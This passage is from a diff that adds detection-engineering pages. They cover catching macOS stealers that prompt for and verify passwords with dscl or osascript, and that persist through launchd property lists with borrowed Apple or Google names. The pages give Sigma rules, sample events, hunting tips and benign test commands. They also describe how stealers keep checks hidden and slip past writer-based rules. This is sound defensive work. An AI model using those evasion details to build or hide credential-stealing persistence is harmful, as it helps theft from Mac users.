+The MacSync samples that Datadog analysed take whatever was typed, without a `dscl` call. [Huntress](https://www.huntress.com/blog/macsync-stealer-rat-reverse-engineering) describes a MacSync build that does run `dscl . authonly`, so expect both. The [ClickFix rule for piped shells](https://detection.studio/docs/deeper/clickfix#macos-terminal-pastes) sees its `curl` and bare `osascript`.
+
+A stealer can also keep the check out of the `dscl` command line. `dscl` accepts its commands on stdin, `sudo -S` tests a password that arrives through a pipe, and compiled malware can call Apple's Open Directory framework without starting a process. A dialog in a compiled app is no guarantee of that: Microsoft tells defenders to search for `dscl -authonly` from the fake `systemupdate.app` that [Sapphire Sleet](https://www.microsoft.com/en-us/security/blog/2026/04/16/dissecting-sapphire-sleets-macos-intrusion-from-lure-to-compromise/) used. When the check stays hidden, look for the persistence that follows.
+
+- [Launch agents and daemons](https://detection.studio/docs/deeper/launch-agents): The property lists that SHub, AMOS and Sapphire Sleet wrote after they had the password.
+
+## Hunting tips
+
+- Count `dscl` checks per user. Datadog found that SHub allows ten attempts, so a run of them within a few minutes shows a user retyping the password, and the last one is probably right.
+- Look at what the parent of `dscl` started next. A `curl` upload or an archive tool in the same process tree means the theft is finished and the [saved credentials](https://detection.studio/docs/deeper/secrets-sweeps) on that Mac need rotating.
+- Search for `osascript` with no arguments whose parent is a shell. Developers rarely pipe AppleScript by hand.
+
+## Testing the rules
+
+These rules pass on the events shown here. They haven't run on a real Mac yet.
+
+Run both commands on a test Mac. The password is wrong on purpose, and `dscl` still writes the process event. A managed Mac may count it toward the account's lockout policy.
+
+```bash
+dscl . -authonly "$USER" not-my-password
+```
+
+```bash
+osascript -e 'display dialog "Detection test" default answer "" with hidden answer'
+```
+
+[Atomic Red Team](https://detection.studio/docs/detection-as-code/deployment#run-one-atomic-by-hand) has two macOS prompts under T1056.002. Neither one calls `dscl`, so they test the medium rule only.
+
+## Sigma rules on GitHub
+
+| Rule | Repository | Covers |
+| --- | --- | --- |
+| [GUI Input Capture - macOS](https://github.com/SigmaHQ/sigma/blob/master/rules/macos/process_creation/proc_creation_macos_gui_input_capture.yml) | SigmaHQ/sigma | `osascript -e` dialogs with an answer field and words such as `password` or `admin`, at low |
+| [Password Validation via dscl -authonly](https://github.com/Karib0u/rustinel-rules/blob/main/rules/sigma/macos/proc_creation_macos_dscl_authonly.yml) | Karib0u/rustinel-rules | The `dscl` check |
+| [osascript Hidden-Answer Password Prompt](https://github.com/Karib0u/rustinel-rules/blob/main/rules/sigma/macos/proc_creation_macos_osascript_admin_prompt.yml) | Karib0u/rustinel-rules | Hidden input on the `osascript` command line |
+| [sudo Password from Stdin or JXA Objective-C Import](https://github.com/Karib0u/rustinel-rules/blob/main/rules/sigma/macos/proc_creation_macos_stealer_execution.yml) | Karib0u/rustinel-rules | `sudo -S` and its long form |
+
+## References
+
+- [Huntress: Analysis of the MacSync stealer and RAT](https://www.huntress.com/blog/macsync-stealer-rat-reverse-engineering)
+- [Datadog Security Labs: Tech impersonators, ClickFix and macOS infostealers](https://securitylabs.datadoghq.com/articles/tech-impersonators-clickfix-and-macos-infostealers/)
+- [Microsoft: ClickFix campaign uses fake macOS utilities lures to deliver infostealers](https://www.microsoft.com/en-us/security/blog/2026/05/06/clickfix-campaign-uses-fake-macos-utilities-lures-deliver-infostealers/)
+- [Microsoft: Dissecting Sapphire Sleet's macOS intrusion](https://www.microsoft.com/en-us/security/blog/2026/04/16/dissecting-sapphire-sleets-macos-intrusion-from-lure-to-compromise/)
+- [Elastic: Suspicious Dscl Auth Validation](https://github.com/elastic/protections-artifacts/blob/main/behavior/rules/macos/execution_suspicious_dscl_auth_validation.toml)
+- [Elastic: Prompt for Credentials with Osascript](https://github.com/elastic/detection-rules/blob/main/rules/macos/credential_access_promt_for_pwd_via_osascript.toml)
+- [Atomic Red Team: T1056.002](https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1056.002/T1056.002.yaml)
+- [ATT&CK T1056.002: GUI Input Capture](https://attack.mitre.org/techniques/T1056/002/)
+
+
+# Launch agents and daemons
+
+> Catch malware that writes a property list for launchd, borrows a vendor's name for it or arrives in a package.
+
+Source: https://detection.studio/docs/deeper/launch-agents
+
+> [!TIP] Page summary
+> - Pair a rule on the program that writes the `.plist` with one on `com.apple.` names outside Apple's folders.
+> - Compare new daemons with the packages you deploy, because a `.pkg` writes its files through Apple's installer.
+> - Ask for background task events, which name the program a launch item starts.
+
+Mac malware starts again after a reboot by leaving a property list for `launchd`, the process that runs background jobs. A daemon in `/Library/LaunchDaemons` runs as root and takes root to install, while an agent in `~/Library/LaunchAgents` runs as the user who logs in and needs only that user's rights to create.
+
+| Malware | Property list | Starts |
+| --- | --- | --- |
+| [SHub](https://securitylabs.datadoghq.com/articles/tech-impersonators-clickfix-and-macos-infostealers/) | `~/Library/LaunchAgents/com.google.keystone.agent.plist` | A fake `GoogleUpdate` every 60 seconds |
+| [AMOS](https://www.microsoft.com/en-us/security/blog/2026/05/06/clickfix-campaign-uses-fake-macos-utilities-lures-deliver-infostealers/) | `/Library/LaunchDaemons/com.finder.helper.plist` | `/bin/bash` on the hidden script `~/.agent` |
+| [Sapphire Sleet](https://www.microsoft.com/en-us/security/blog/2026/04/16/dissecting-sapphire-sleets-macos-intrusion-from-lure-to-compromise/) | `/Library/LaunchDaemons/com.google.webkit.service.plist` | `icloudz`, from the user's `Application Support` folder |
+
+## Logs to collect
+
+| Log | Written when | Setting |
+| --- | --- | --- |
+| [macOS file creation](https://detection.studio/docs/sources/linux-macos#macos-file-creation) | A program creates a file, renames one into place or closes one that it changed, depending on which Endpoint Security events the sensor subscribes to | An EDR sensor that reads Apple's Endpoint Security events |
+
+## Common rule failures
+
+A rule on shells and copy tools that write to the launch folders catches malware delivered as a script. Two of the attacks below get past it. Look at the program that wrote each file.
+
+```sigma live exercise focus="7-30"
+title: Launch item written by a shell or script tool
+id: 5a1d9e84-7c30-4f6b-8b2a-e6f40c7d1395
+logsource:
+  product: macos
+  category: file_event
+detection:
+  selection_file:
+    TargetFilename|contains:
+      - '/Library/LaunchAgents/'
+      - '/Library/LaunchDaemons/'
+    TargetFilename|endswith: '.plist'
+  selection_writer:
+    - Image|endswith:
+        - '/bash'
+        - '/sh'
+        - '/zsh'
+        - '/dash'
+        - '/cp'
+        - '/mv'
+        - '/cat'
+        - '/tee'
+        - '/ditto'
+        - '/curl'
+        - '/osascript'
+        - '/perl'
+        - '/ruby'
+        - '/PlistBuddy'
+    - Image|contains: '/python'
+  condition: all of selection_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A stealer's shell script writes an agent with Google's name", "Image": "/bin/zsh", "TargetFilename": "/Users/jdoe/Library/LaunchAgents/com.google.keystone.agent.plist", "User": "jdoe"},
+  {"_expect": true, "_note": "A malicious package has Apple's installer put the file in place", "Image": "/System/Library/PrivateFrameworks/PackageKit.framework/Versions/A/Resources/shove", "TargetFilename": "/Library/LaunchDaemons/com.apple.syshelper.plist", "User": "root"},
+  {"_expect": true, "_note": "A compiled implant registers itself", "Image": "/Users/jdoe/Library/Caches/updater", "TargetFilename": "/Users/jdoe/Library/LaunchAgents/com.apple.softwareupdate.helper.plist", "User": "jdoe"},
+  {"_expect": false, "_note": "A chat client registers its own agent", "Image": "/Applications/Contoso Chat.app/Contents/MacOS/Contoso Chat", "TargetFilename": "/Users/jdoe/Library/LaunchAgents/com.contoso.chat.plist", "User": "jdoe"},
+  {"_expect": false, "_note": "sudo brew services installs a daemon on an Intel Mac", "Image": "/usr/local/Homebrew/Library/Homebrew/vendor/portable-ruby/current/bin/ruby", "TargetFilename": "/Library/LaunchDaemons/homebrew.mxcl.dnsmasq.plist", "User": "root"},
+  {"_expect": false, "_note": "The Contoso VPN package copies its daemon from a script", "Image": "/bin/cp", "TargetFilename": "/Library/LaunchDaemons/com.contoso.vpn.plist", "User": "root"}
+]
+```
+```yaml filter focus="8-21"
+title: Contoso VPN and Homebrew launch items
+logsource:
+  product: macos
+  category: file_event
+filter:
+  rules:
+    - 5a1d9e84-7c30-4f6b-8b2a-e6f40c7d1395 # Launch item written by a shell or script tool
+  selection_vpn:
+    TargetFilename: '/Library/LaunchDaemons/com.contoso.vpn.plist'
+    Image: '/bin/cp'
+    User: 'root'
+  selection_homebrew:
+    TargetFilename|contains:
+      - '/Library/LaunchAgents/homebrew.mxcl.'
+      - '/Library/LaunchDaemons/homebrew.mxcl.'
+    Image|startswith:
+      - '/opt/homebrew/'
+      - '/usr/local/Homebrew/'
+    Image|endswith: '/ruby'
+  condition: not 1 of selection_*
+```
+
+Before reading on, try to write a second rule that catches the two missed files and leaves the chat client alone.
+
+## Borrowed vendor names
+
+> [!SUCCESS]- Show the answer
+> Match on the name. Apple keeps its own launch items under `/System/Library` and `/Library/Apple/System/Library`, so `com.apple.` in the other launch folders deserves a look, whoever wrote the file.
+
+```sigma live focus="6-16"
+title: Launch item with an Apple name outside the system folder
+logsource:
+  product: macos
+  category: file_event
+detection:
+  selection:
+    TargetFilename|contains:
+      - '/Library/LaunchAgents/com.apple.'
+      - '/Library/LaunchDaemons/com.apple.'
+    TargetFilename|endswith: '.plist'
+  filter_main_apple:
+    TargetFilename|startswith:
+      - '/System/Library/'
+      - '/Library/Apple/System/Library/'
+  condition: selection and not 1 of filter_main_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An implant registers itself under an Apple name", "Image": "/Users/jdoe/Library/Caches/updater", "TargetFilename": "/Users/jdoe/Library/LaunchAgents/com.apple.softwareupdate.helper.plist", "User": "jdoe"},
+  {"_expect": true, "_note": "A malicious package has Apple's installer put the file in place", "Image": "/System/Library/PrivateFrameworks/PackageKit.framework/Versions/A/Resources/shove", "TargetFilename": "/Library/LaunchDaemons/com.apple.syshelper.plist", "User": "root"},
+  {"_expect": false, "_note": "A macOS update replaces a system agent", "Image": "/System/Library/PrivateFrameworks/PackageKit.framework/Versions/A/Resources/shove", "TargetFilename": "/System/Library/LaunchAgents/com.apple.Finder.plist", "User": "root"},
+  {"_expect": false, "_note": "A chat client uses its own name", "Image": "/Applications/Contoso Chat.app/Contents/MacOS/Contoso Chat", "TargetFilename": "/Users/jdoe/Library/LaunchAgents/com.contoso.chat.plist", "User": "jdoe"}
+]
+```
+
+Apple's own optional downloads can set this rule off, and each needs a filter on its exact path.
+
+Names such as `com.google.` need a signature check, because Google's updater writes to the same folders. Elastic's [rule for masqueraded property lists](https://github.com/elastic/protections-artifacts/blob/main/behavior/rules/macos/persistence_persistence_via_a_masqueraded_plist_filename.toml) pairs Google, Microsoft and Adobe names with an unsigned or untrusted writer. Do the same if your sensor puts the code signature on file events.
+
+## Packages and trusted writers
+
+A `.pkg` hides its real author, because Apple's installer does the writing. The writer rule stays quiet, and the name rule helps only when the package borrows an Apple name. For the rest, compare new daemons with the packages you deploy.
+
+Packages that copy a daemon from a script are the noise in the writer rule. Filter each one on its full path. Homebrew's entry is weaker, because its folders belong to the user who installed it and malware that runs as that user can put its own `ruby` there, so leave the entry out on Macs without Homebrew.
+
+`defaults write` gets past the list too. It hands the change to `cfprefsd`, which then shows up as the writer, so look for `defaults` with a launch folder in process events.
+
+## Background task events
+
+Since macOS 13, Endpoint Security has reported each launch item that macOS registers in one event, [`btm_launch_item_add`](https://developer.apple.com/documentation/endpointsecurity/es_event_btm_launch_item_add_t). It holds the property list's URL, the program it starts and the process that asked for it, which a file event splits across the file's contents and the writer. Print them on a test Mac while you install something.
+
+```bash
+sudo eslogger btm_launch_item_add
+```
+
+The same item can be reported more than once without a change, and the program path and requesting process are optional fields. Ask your endpoint detection and response (EDR) vendor whether the event is collected. Nebulock's rule in the table below reads it under a `background_task` category, which your pipeline has to map. It checks the program and not the arguments, so by its own description it leaves out `/bin/bash` with a script, the way AMOS starts.
+
+## Hunting tips
+
+- Compare launch items across the fleet. Open the ones that exist on a single Mac and start a program under `/Users`. [Stack counting](https://detection.studio/docs/baselining) does this with file events alone.
+- Look for `launchd` starting `bash`, `osascript` or Python on a hidden file, as AMOS does with `~/.agent`. Process events are enough for this one.
+- Search for writes to the launch folders shortly after a [password check with `dscl`](https://detection.studio/docs/deeper/macos-password-prompts). AMOS needs the password before it can install its daemon.
+- Read `ProgramArguments` before you delete the property list. The file it names is the implant, and it stays on disk.
+
+## Testing the rules
+
+These rules pass on the events shown here. They haven't run on a real Mac yet.
+
+The first command puts a text file in the agents folder, which should set off the writer rule. `launchd` can't start it.
+
+```bash
+cp /etc/hosts ~/Library/LaunchAgents/com.example.test.plist
+```
+
+```bash
+rm ~/Library/LaunchAgents/com.example.test.plist
+```
+
+[Atomic Red Team](https://detection.studio/docs/detection-as-code/deployment#run-one-atomic-by-hand) covers both folders with T1543.001 test 1 and T1543.004 test 1. Both copy a property list with `sudo cp` and load it.
+
+## Sigma rules on GitHub
+
+| Rule | Repository | Covers |
+| --- | --- | --- |
+| [Potential Persistence Via PlistBuddy](https://github.com/SigmaHQ/sigma/blob/master/rules/macos/process_creation/proc_creation_macos_persistence_via_plistbuddy.yml) | SigmaHQ/sigma | `PlistBuddy` setting `RunAtLoad` in a launch folder |
+| [Atomic MacOS Stealer - Persistence Indicators](https://github.com/SigmaHQ/sigma/blob/master/rules-emerging-threats/2025/Malware/Atomic-MacOS-Stealer/file_event_macos_malware_amos_persistence.yml) | SigmaHQ/sigma | The AMOS daemon by name, and `curl` writing `.helper` |
+| [Launch Agent or Daemon Plist Written by a Shell or Scripting Process](https://github.com/Karib0u/rustinel-rules/blob/main/rules/sigma/macos/file_event_macos_launch_persistence_scripted.yml) | Karib0u/rustinel-rules | Launch folders by writer |
+| [Launch Agent or Daemon Registered from a User or Temporary Location](https://github.com/Nebulock-Inc/macos-coresigma/blob/main/rules/esf/macos_btm_launch_item_added.yml) | Nebulock-Inc/macos-coresigma | Background task events |
+
+## References
+
+- [Apple: launchd.plist manual page](https://github.com/apple-oss-distributions/launchd/blob/main/man/launchd.plist.5)
+- [Apple: es_event_btm_launch_item_add_t](https://developer.apple.com/documentation/endpointsecurity/es_event_btm_launch_item_add_t)
+- [Microsoft: ClickFix campaign uses fake macOS utilities lures to deliver infostealers](https://www.microsoft.com/en-us/security/blog/2026/05/06/clickfix-campaign-uses-fake-macos-utilities-lures-deliver-infostealers/)
+- [Microsoft: Dissecting Sapphire Sleet's macOS intrusion](https://www.microsoft.com/en-us/security/blog/2026/04/16/dissecting-sapphire-sleets-macos-intrusion-from-lure-to-compromise/)
+- [Datadog Security Labs: Tech impersonators, ClickFix and macOS infostealers](https://securitylabs.datadoghq.com/articles/tech-impersonators-clickfix-and-macos-infostealers/)
+- [Elastic: Persistence via a Masqueraded Plist Filename](https://github.com/elastic/protections-artifacts/blob/main/behavior/rules/macos/persistence_persistence_via_a_masqueraded_plist_filename.toml)
+- [Atomic Red Team: T1543.001](https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1543.001/T1543.001.yaml)
+- [ATT&CK T1543.001: Launch Agent](https://attack.mitre.org/techniques/T1543/001/)
+- [ATT&CK T1543.004: Launch Daemon](https://attack.mitre.org/techniques/T1543/004/)
 
 
 # Machine-speed sessions
